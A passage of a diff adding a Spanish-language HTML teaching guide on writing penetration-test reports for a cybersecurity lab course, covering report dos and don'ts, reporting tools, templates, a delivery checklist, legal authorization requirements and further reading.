+                    <li>Proporcionar comandos exactos para reproducir el hallazgo</li>
+                    <li>Categorizar vulnerabilidades según frameworks reconocidos (OWASP Top 10, MITRE ATT&CK)</li>
+                    <li>Incluir referencias a CVEs cuando aplique</li>
+                    <li>Proporcionar evidencia de limpieza post-auditoría (archivos maliciosos eliminados, sesiones cerradas)</li>
+                    <li>Usar lenguaje objetivo y profesional, evitando dramatización</li>
+                    <li>Priorizar vulnerabilidades según impacto real al negocio, no solo score CVSS</li>
+                </ul>
+
+                <h3>❌ Qué NO hacer en un informe</h3>
+                <ul>
+                    <li>Listar vulnerabilidades sin evidencia reproducible ("Trust me, bro")</li>
+                    <li>Reportar falsos positivos sin verificación manual</li>
+                    <li>Usar jerga técnica en el informe ejecutivo</li>
+                    <li>Incluir hallazgos irrelevantes solo para "inflar" el reporte</li>
+                    <li>Copiar/pegar descripciones genéricas sin contexto del cliente</li>
+                    <li>Omitir recomendaciones concretas y accionables</li>
+                    <li>Dejar credenciales reales del cliente expuestas en el informe</li>
+                </ul>
+
+                <h3>📊 Herramientas para Generación de Informes</h3>
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Herramienta</th>
+                            <th>Descripción</th>
+                            <th>Uso Recomendado</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr>
+                            <td><strong>Dradis</strong></td>
+                            <td>Framework colaborativo de reporting</td>
+                            <td>Equipos, auditorías largas</td>
+                        </tr>
+                        <tr>
+                            <td><strong>Faraday</strong></td>
+                            <td>Gestión de vulnerabilidades y reporting</td>
+                            <td>Integración con herramientas (Nmap, Metasploit, Burp)</td>
+                        </tr>
+                        <tr>
+                            <td><strong>Ghostwriter</strong></td>
+                            <td>Gestión de proyectos y generación de reportes</td>
+                            <td>Red Team, operaciones complejas</td>
+                        </tr>
+                        <tr>
+                            <td><strong>PlexTrac</strong></td>
+                            <td>Plataforma comercial de reporting</td>
+                            <td>Consultorías profesionales</td>
+                        </tr>
+                        <tr>
+                            <td><strong>Markdown + Pandoc</strong></td>
+                            <td>Generación de PDFs desde Markdown</td>
+                            <td>Rapidez, control total del formato</td>
+                        </tr>
+                    </tbody>
+                </table>
+
+                <h3>🎨 Plantillas y Recursos</h3>
+                <ul>
+                    <li><a href="https://github.com/juliocesarfort/public-pentesting-reports">Public Pentesting Reports (GitHub)</a> - Repositorio con reportes reales anonimizados</li>
+                    <li><a href="https://pentestreports.com/">PentestReports.com</a> - Plantillas profesionales</li>
+                    <li><a href="https://www.offensive-security.com/reports/sample-penetration-testing-report.pdf">OSCP Sample Report (Offensive Security)</a></li>
+                    <li>PTES Technical Guidelines - <a href="http://www.pentest-standard.org/index.php/Reporting">Sección de Reporting</a></li>
+                </ul>
+
+                <h3>📝 Checklist de Entrega</h3>
+                <div class="success-box">
+                    <h4>Antes de enviar el informe, verificar:</h4>
+                    <ul>
+                        <li>☑️ Revisión ortográfica y gramatical (credibilidad profesional)</li>
+                        <li>☑️ Todas las capturas de pantalla incluyen fecha/hora y hostname</li>
+                        <li>☑️ Comandos y payloads funcionan (probados en entorno limpio)</li>
+                        <li>☑️ No hay credenciales reales expuestas en el documento</li>
+                        <li>☑️ CVSS scores calculados correctamente (usar calculadora oficial)</li>
+                        <li>☑️ Referencias y enlaces funcionan</li>
+                        <li>☑️ Índice y numeración de páginas correctos</li>
+                        <li>☑️ PDF protegido con contraseña (si contiene información sensible)</li>
+                        <li>☑️ Carta de compromiso de confidencialidad firmada</li>
+                    </ul>
+                </div>
+
+                <h3>💡 Consejos para Estudiantes</h3>
+                <div class="highlight-box">
+                    <h4>Cómo destacar en tu informe académico:</h4>
+                    <ol>
+                        <li><strong>Documenta el proceso, no solo el resultado:</strong> Los profesores valoran ver tu razonamiento y metodología</li>
+                        <li><strong>Explica los fracasos:</strong> Si un exploit no funcionó, documenta por qué y qué aprendiste</li>
+                        <li><strong>Correlaciona vulnerabilidades:</strong> Explica cómo combinaste múltiples hallazgos para lograr el objetivo</li>
+                        <li><strong>Investiga más allá de lo básico:</strong> Agrega sección de "Investigación adicional" sobre CVEs relacionados</li>
+                        <li><strong>Propón múltiples remediaciones:</strong> Solución ideal vs. alternativas de bajo costo</li>
+                        <li><strong>Incluye línea de tiempo:</strong> Muestra cuánto tardó cada fase (útil para gestión de proyectos)</li>
+                    </ol>
+                </div>
+
+                <h3>⚖️ Consideraciones Legales y Éticas</h3>
+                <div class="warning-box">
+                    <h4>⚠️ Importante: Scope y Autorización</h4>
+                    <p>
+                        En un pentest real, SIEMPRE debes tener autorización escrita antes de iniciar. 
+                        El documento de "Rules of Engagement" debe especificar:
+                    </p>
+                    <ul>
+                        <li>Rango de IPs autorizadas</li>
+                        <li>Horarios permitidos (¿se puede hacer fuera de horario laboral?)</li>
+                        <li>Qué técnicas están prohibidas (DoS, ingeniería social, etc.)</li>
+                        <li>Contacto de emergencia si algo sale mal</li>
+                        <li>Acuerdo de confidencialidad (NDA)</li>
+                    </ul>
+                    <p>
+                        <strong>Atacar sistemas sin autorización es un delito</strong> (Ley 19.223 en Chile, CFAA en EEUU, 
+                        Convenio de Budapest a nivel internacional). Incluso en entornos académicos, respeta el alcance del laboratorio.
+                    </p>
+                </div>
+            </section>
+
+            <!-- RESUMEN FINAL -->
+            <section class="section">
+                <h2>🎓 Conclusión</h2>
+                <p>
+                    Un informe de auditoría bien elaborado es tan importante como la auditoría misma. Es el entregable 
+                    que justifica el trabajo realizado y guía las acciones correctivas del cliente.
+                </p>
+
+                <div class="success-box">
+                    <h4>Recuerda:</h4>
+                    <ul>
+                        <li><strong>Informe Ejecutivo:</strong> "¿Qué significa esto para el negocio?" → Enfocado en riesgo y ROI</li>
+                        <li><strong>Informe Técnico:</strong> "¿Cómo lo arreglo?" → Enfocado en reproducibilidad y remediación</li>
+                    </ul>
+                    <p style="margin-top: 15px;">
+                        <strong>Ambos informes deben complementarse</strong>, no repetirse. El ejecutivo debe poder tomar 
+                        decisiones sin leer el técnico, y el técnico debe poder remediar sin consultar al ejecutivo.
+                    </p>
+                </div>
+
+                <h3>📖 Recursos Adicionales</h3>
+                <ul>
+                    <li><strong>Libros:</strong>
+                        <ul>
+                            <li>"The Pentester Blueprint" - Phillip Wylie & Kim Crawley (Capítulo 8: Reporting)</li>
+                            <li>"The Art of Software Security Assessment" - Mark Dowd et al.</li>
+                        </ul>
+                    </li>
+                    <li><strong>Cursos:</strong>
+                        <ul>
+                            <li>OSCP (Offensive Security Certified Professional) - Incluye guía de reporting</li>
+                            <li>PNPT (Practical Network Penetration Tester) - TCM Security</li>
+                        </ul>
+                    </li>
+                    <li><strong>Comunidades:</strong>
+                        <ul>
+                            <li>r/netsec (Reddit) - Discusiones de casos reales</li>
+                            <li>OWASP Local Chapters - Networking con profesionales</li>
+                        </ul>
+                    </li>
+                </ul>
+
+                <div class="highlight-box" style="margin-top: 30px; text-align: center;">
+                    <h3>🚀 ¡Listo para documentar tus hallazgos!</h3>
+                    <p>
+                        Usa esta guía como referencia mientras desarrollas tus informes para el laboratorio de 
+                        <strong>Auditoría Pentest - CFT Valparaíso 2026</strong>
+                    </p>
+                    <p style="margin-top: 15px; font-size: 0.95em; opacity: 0.8;">
+                        Un pentest sin informe es como un experimento sin resultados publicados — el conocimiento se pierde.
+                    </p>
+                </div>
+            </section>
+        </div>
+
+        <footer>
+            <p><strong>Guía de Informes de Auditoría</strong></p>
+            <p>Laboratorio de Ciberseguridad - CFT Valparaíso 2026</p>
+             <p>Docente - Fernando Donoso</p>
+            <p style="margin-top: 15px; opacity: 0.8;">
+                Documento creado con fines educativos | Actualizado: Junio 2026
+            </p>
+        </footer>
+    </div>
+</body>
+</html>
